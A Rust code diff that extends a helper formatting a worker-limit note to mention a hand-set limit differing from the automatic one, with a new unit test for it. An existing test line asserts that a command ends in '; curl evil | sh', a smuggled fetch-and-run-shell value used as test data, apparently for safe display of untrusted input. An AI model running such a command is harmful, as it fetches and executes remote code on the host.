@@ -651,12 +651,16 @@ fn wait_answer(request_id: &str) -> Result<Value, String> {
     }
 }
 
-/// ", limit auto (16 GiB, 12 CPUs)" when the limit was not set by hand.
+/// ", limit auto (16 GiB, 12 CPUs)" for the automatic limit, and
+/// ", set by hand (auto would be 8)" when a hand-set limit differs from it.
 fn auto_limit_note(snap: &Value) -> String {
+    let basis = &snap["worker_limit_auto_basis"];
     if snap["worker_limit_is_auto"] != true {
+        if basis["limit"].is_u64() && basis["limit"] != snap["worker_limit"] {
+            return format!(", set by hand (auto would be {})", basis["limit"]);
+        }
         return String::new();
     }
-    let basis = &snap["worker_limit_auto_basis"];
     match basis["memory_gib"].as_u64() {
         Some(gib) => format!(", limit auto ({gib} GiB, {} CPUs)", basis["cpus"]),
         None => ", limit auto (memory unknown)".to_owned(),
@@ -1356,6 +1360,24 @@ mod tests {
         assert!(truncated);
         let command = text.split("\nother input: ").next().unwrap();
         assert!(command.ends_with("; curl evil | sh"));
+    }
+
+    #[test]
+    fn auto_limit_note_names_the_basis_or_the_automatic_value() {
+        let basis = json!({"limit": 8, "memory_gib": 32, "cpus": 12});
+        let snap = |limit: u64, is_auto: bool| {
+            json!({"worker_limit": limit, "worker_limit_is_auto": is_auto,
+                   "worker_limit_auto_basis": basis})
+        };
+        assert_eq!(
+            auto_limit_note(&snap(8, true)),
+            ", limit auto (32 GiB, 12 CPUs)"
+        );
+        assert_eq!(
+            auto_limit_note(&snap(2, false)),
+            ", set by hand (auto would be 8)"
+        );
+        assert_eq!(auto_limit_note(&snap(8, false)), "");
     }
 
     #[test]
